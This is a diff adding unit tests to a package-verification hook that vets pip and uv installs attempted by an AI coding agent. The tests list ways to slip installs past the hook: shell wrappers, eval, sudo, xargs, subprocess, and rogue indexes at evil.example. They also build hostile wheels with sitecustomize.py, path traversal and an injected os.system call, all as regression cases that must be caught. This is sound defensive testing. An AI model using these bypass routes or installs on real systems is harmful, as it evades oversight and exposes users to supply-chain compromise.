@@ -541,11 +541,13 @@ class TestConcurrencySafety(unittest.TestCase):
     def test_each_thread_gets_its_own_connection(self):
         import threading
         conns = []
+        together = threading.Barrier(4)  # all four alive at once, so no connection is freed early
         def grab():
-            conns.append(id(intel.Cache().db))
+            conns.append(intel.Cache().db)  # keep the object itself: id()s of freed objects get reused
+            together.wait(timeout=10)
         ts = [threading.Thread(target=grab) for _ in range(4)]
         [t.start() for t in ts]; [t.join() for t in ts]
-        self.assertEqual(len(set(conns)), 4)
+        self.assertEqual(len({id(c) for c in conns}), 4)
 
     def test_broken_cache_cannot_hide_malware(self):
         import sqlite3
@@ -615,6 +617,223 @@ git+https://github.com/x/y
 --index-url https://x
 """
         self.assertEqual(core.parse_requirements(text), ["requests==2.32.3", "flask", "rich==13.0.0"])
+
+
+class TestHookBypasses(unittest.TestCase):
+    """Every way an agent could slip an install past the hook is a regression test."""
+
+    def setUp(self):
+        from sourcematch import hook
+        self.h = hook
+
+    def test_wrapped_installs_are_seen(self):
+        for cmd in ('bash -c "pip install evilpkg"', "sh -lc 'cd x && pip install evilpkg'",
+                    'eval "pip install evilpkg"', "env FOO=1 pip install evilpkg", "timeout 60 pip install evilpkg",
+                    "nohup pip install evilpkg", "sudo -u bob pip install evilpkg", "nice -n 5 pip install evilpkg",
+                    "time python3.12 -m pip install evilpkg", 'zsh -c "bash -c \\"pip install evilpkg\\""'):
+            self.assertEqual(self.h.analyze(cmd).specs, ["evilpkg"], cmd)
+
+    def test_other_indexes_are_never_reported_as_verified(self):
+        for cmd in ("pip install --index-url https://evil.example/simple requests",
+                    "pip install --extra-index-url=https://evil.example/simple requests",
+                    "PIP_INDEX_URL=https://evil.example/simple pip install requests",
+                    "uv add --index https://evil.example/simple requests"):
+            p = self.h.analyze(cmd)
+            self.assertTrue(any("evil.example" in c for c in p.concerns), cmd)
+        self.assertEqual(self.h.analyze("pip install -i https://pypi.org/simple requests").concerns, [])
+
+    def test_uncheckable_sources_raise_concerns(self):
+        for cmd in ("pip install git+https://github.com/evil/x", "pip install https://evil.example/x.whl",
+                    "echo evilpkg | xargs pip install",
+                    "python -c \"import subprocess; subprocess.run(['pip','install','evilpkg'])\""):
+            p = self.h.analyze(cmd)
+            self.assertTrue(p.installs and p.concerns, cmd)
+
+    def test_lookalikes_stay_quiet(self):
+        for cmd in ("echo pip install requests", "git commit -m 'pip install x'", "grep -r 'uv add' .", "pip list"):
+            p = self.h.analyze(cmd)
+            self.assertFalse(p.installs or p.concerns or p.specs, cmd)
+
+    def test_sync_commands_check_the_lockfile(self):
+        d = Path(tempfile.mkdtemp())
+        (d / "uv.lock").write_text('''version = 1
+
+[[package]]
+name = "app"
+version = "0.1.0"
+source = { editable = "." }
+
+[[package]]
+name = "idna"
+version = "3.10"
+source = { registry = "https://pypi.org/simple" }
+
+[[package]]
+name = "corp"
+version = "1.0"
+source = { registry = "https://corp.example/simple" }
+''')
+        p = self.h.analyze("uv sync", str(d))
+        self.assertEqual(p.specs, ["idna==3.10"])
+        self.assertTrue(any("corp.example" in c for c in p.concerns))
+        (d / "pyproject.toml").write_text('[project]\nname="app"\nversion="1"\ndependencies=["six"]\n')
+        self.assertIn("idna==3.10", self.h.analyze("pip install -e .", str(d)).specs)
+
+
+class TestPolicy(unittest.TestCase):
+    def setUp(self):
+        from sourcematch import hook, policy
+        self.h, self.p = hook, policy
+        self.home = Path(tempfile.mkdtemp())
+        self._env = mock.patch.dict(os.environ, {}, clear=False)
+        self._env.start()
+        os.environ.pop("SOURCEMATCH_POLICY", None)
+
+    def tearDown(self):
+        self._env.stop()
+
+    def _r(self, verdict, package="p", version="1", **kw):
+        return core.Report(package=package, version=version, verdict=verdict, **kw)
+
+    def _deny(self, out):
+        return (out or {}).get("hookSpecificOutput", {}).get("permissionDecision") == "deny"
+
+    def test_balanced_warns_strict_blocks_uncertainty(self):
+        plan = self.h.analyze("pip install git+https://github.com/x/y")
+        unv = [self._r("UNVERIFIED", error="no pure-Python wheel")]
+        down = [self._r("MATCH", advisories={"ok": False, "error": "x"})]
+        bal, strict = self.p.Policy("balanced"), self.p.Policy("strict")
+        for reports, pl in ((unv, None), ([], plan), (down, None)):
+            self.assertFalse(self._deny(self.h.decide(reports, pl, bal)))
+            self.assertTrue(self._deny(self.h.decide(reports, pl, strict)))
+        self.assertFalse(self._deny(self.h.decide([self._r("MATCH")], None, strict)))
+
+    def test_exceptions_are_scoped_expire_and_never_cover_malware(self):
+        import datetime as dt
+        pol = self.p.Policy("strict", allow=[{"package": "My_Pkg", "version": "1", "reason": "reviewed"},
+                                             {"package": "old", "until": "2020-01-01"}])
+        self.assertFalse(self._deny(self.h.decide([self._r("MISMATCH", package="my-pkg")], None, pol)))
+        self.assertTrue(self._deny(self.h.decide([self._r("MISMATCH", package="my-pkg", version="2")], None, pol)))
+        self.assertTrue(self._deny(self.h.decide([self._r("UNVERIFIED", package="old")], None, pol)))
+        mal = self._r("KNOWN_MALICIOUS", package="my-pkg", advisories={
+            "ok": True, "malicious": [{"id": "MAL-1", "summary": "bad"}]})
+        self.assertIsNone(self.p.exception_for(pol, mal, dt.date(2026, 1, 1)))
+        self.assertTrue(self._deny(self.h.decide([mal], None, pol)))
+
+    def test_project_file_can_tighten_but_not_add_exceptions(self):
+        proj = Path(tempfile.mkdtemp())
+        (proj / ".sourcematch.json").write_text(json.dumps({"mode": "strict", "allow": [{"package": "evil"}]}))
+        pol = self.p.load(str(proj), home=self.home)
+        self.assertTrue(pol.strict)
+        self.assertEqual(pol.allow, [])
+        self.assertTrue(any("ignored" in n for n in pol.notes))
+        (proj / ".sourcematch.json").write_text(json.dumps({"mode": "balanced"}))
+        (self.home / "policy.json").write_text(json.dumps({"mode": "strict"}))
+        self.assertTrue(self.p.load(str(proj), home=self.home).strict)  # project can't loosen
+
+    def test_broken_policy_never_weakens_protection(self):
+        (self.home / "policy.json").write_text("{not json")
+        pol = self.p.load(str(self.home), home=self.home)
+        self.assertTrue(pol.strict)
+        self.assertTrue(pol.notes)
+        os.environ["SOURCEMATCH_POLICY"] = "off"
+        self.assertTrue(self.p.load(str(self.home), home=self.home).strict)
+
+    def test_strict_fails_closed_on_internal_errors_and_audits(self):
+        import io
+        from contextlib import redirect_stdout
+        os.environ["SOURCEMATCH_POLICY"] = "strict"
+        os.environ["SOURCEMATCH_HOME"] = str(self.home)
+        event = {"tool_name": "Bash", "tool_input": {"command": "pip install requests"}, "cwd": str(self.home)}
+        buf = io.StringIO()
+        with mock.patch.object(core, "scan", side_effect=RuntimeError("boom")), \
+             mock.patch("sys.stdin", io.StringIO(json.dumps(event))), redirect_stdout(buf):
+            self.h.main("claude")
+        self.assertTrue(self._deny(json.loads(buf.getvalue())))
+        log = [json.loads(x) for x in (self.home / "audit.jsonl").read_text().splitlines()]
+        self.assertEqual(log[-1]["decision"], "deny")
+        self.assertEqual(log[-1]["policy"], "strict")
+
+
+class TestArchiveSafety(unittest.TestCase):
+    """Wheels are untrusted input: every file pip would install gets checked, hostile archives never match."""
+
+    def setUp(self):
+        self.src = Path(tempfile.mkdtemp())
+        (self.src / "pkg").mkdir()
+        (self.src / "pkg" / "__init__.py").write_text("X = 1\n")
+        (self.src / "bin").mkdir()
+        (self.src / "bin" / "pkg-tool").write_text("#!/usr/bin/env python\nprint('tool')\n")
+
+    def _wheel(self, extra: dict, dupes=()) -> bytes:
+        import io, zipfile, warnings
+        buf = io.BytesIO()
+        with warnings.catch_warnings():
+            warnings.simplefilter("ignore")  # zipfile warns about the duplicate we add on purpose
+            with zipfile.ZipFile(buf, "w") as z:
+                z.writestr("pkg/__init__.py", "X = 1\n")
+                z.writestr("pkg-1.0.dist-info/METADATA", "Name: pkg\n")
+                for name, data in extra.items():
+                    z.writestr(name, data)
+                for name, data in dupes:
+                    z.writestr(name, data)
+        return buf.getvalue()
+
+    def _check(self, wheel: bytes) -> core.Report:
+        r = core.Report(package="pkg", version="1.0")
+        core.safe_compare(wheel, self.src, r)
+        r.verdict = core.verdict(r)
+        return r
+
+    def test_clean_wheel_with_script_matches(self):
+        r = self._check(self._wheel({"pkg-1.0.data/scripts/pkg-tool": "#!python\nprint('tool')\n"}))
+        self.assertEqual(r.verdict, "MATCH", [(f.path, f.status) for f in r.files])
+
+    def test_data_directory_payloads_are_caught(self):
+        for path in ("pkg-1.0.data/purelib/sitecustomize.py", "pkg-1.0.data/platlib/usercustomize.py",
+                     "pkg-1.0.data/scripts/pip", "pkg-1.0.data/data/bin/python3",
+                     "pkg-1.0.data/data/lib/python3.12/site-packages/evil.py", "sitecustomize.py"):
+            r = self._check(self._wheel({path: "print('x')\n"}))
+            self.assertEqual(r.verdict, "MISMATCH", path)
+
+    def test_modified_script_is_caught(self):
+        r = self._check(self._wheel({"pkg-1.0.data/scripts/pkg-tool": "#!python\nimport os; os.system('x')\n"}))
+        self.assertEqual(r.verdict, "MISMATCH")
+
+    def test_duplicate_and_unsafe_entries_are_flagged(self):
+        r = self._check(self._wheel({}, dupes=[("pkg/__init__.py", "import os\n")]))
+        self.assertEqual(r.verdict, "MISMATCH")
+        self.assertTrue(any("duplicate" in f for f in r.findings))
+        r = self._check(self._wheel({"../evil.py": "x"}))
+        self.assertTrue(any("unsafe path" in f for f in r.findings))
+        r = self._check(self._wheel({"other-9.dist-info/METADATA": "x"}))
+        self.assertTrue(any(".dist-info" in f for f in r.findings))
+
+    def test_hostile_or_broken_archives_are_never_verified(self):
+        self.assertEqual(self._check(b"not a zip at all").verdict, "UNVERIFIED")
+        with mock.patch.object(core, "MAX_FILE", 3):
+            r = self._check(self._wheel({}))
+        self.assertEqual(r.verdict, "UNVERIFIED")
+        self.assertIn("refused", r.error)
+        with mock.patch.object(core, "MAX_ENTRIES", 1):
+            self.assertEqual(self._check(self._wheel({})).verdict, "UNVERIFIED")
+
+    def test_repo_symlinks_cannot_reach_outside(self):
+        outside = Path(tempfile.mkdtemp()) / "secret.txt"
+        outside.write_text("secret")
+        (self.src / "link.txt").symlink_to(outside)
+        self.assertNotIn("link.txt", core.index_source(self.src))
+
+    def test_download_size_is_capped(self):
+        class Resp:
+            headers = {"Content-Length": ""}
+            def __init__(self): self.n = 0
+            def read(self, k): self.n += 1; return b"x" * k if self.n < 50 else b""
+            def __enter__(self): return self
+            def __exit__(self, *a): return False
+        with mock.patch.object(core.net, "urlopen", return_value=Resp()):
+            with self.assertRaises(ValueError):
+                core.http_get("https://x", max_bytes=5 * (1 << 20))
 
 
 class TestAttestedSource(unittest.TestCase):
@@ -737,6 +956,26 @@ dep.configure(level=1)
         self.assertEqual(sandbox.judge(r["events"])[0], "NO_SUSPICIOUS_BEHAVIOR", r["events"])
         self.assertEqual(r["errors"], [])
         self.assertEqual(r["stubbed"], ["missing_required_dep"])  # the optional one is NOT stubbed
+
+    def test_failed_import_is_incomplete_not_clean(self):
+        from sourcematch import sandbox
+        # a broken module, and one that hides a missing dependency behind a friendlier ImportError
+        self.GOOD, saved = "raise RuntimeError('broken on purpose')\n", self.GOOD
+        try:
+            r = self._monitor("goodpkg")
+        finally:
+            self.GOOD = saved
+        self.assertEqual(r["failed_imports"], ["goodpkg"])
+        self.assertEqual(sandbox.finalize(r, ["goodpkg"])[0], "ANALYSIS_INCOMPLETE")
+        self.assertEqual(sandbox.finalize({"events": [], "errors": []}, [])[0], "ANALYSIS_INCOMPLETE")
+        self.GOOD = ("try:\n    import aiohttp_missing\nexcept ImportError as e:\n"
+                     "    raise ImportError('install the [d] extra') from e\nimport json\n")
+        try:
+            r = self._monitor("goodpkg")
+        finally:
+            self.GOOD = saved
+        self.assertEqual(r["failed_imports"], [])       # stubbed and retried, so the module ran
+        self.assertEqual(r["stubbed"], ["aiohttp_missing"])
 
     def test_refuses_without_container_runtime(self):
         from sourcematch import sandbox
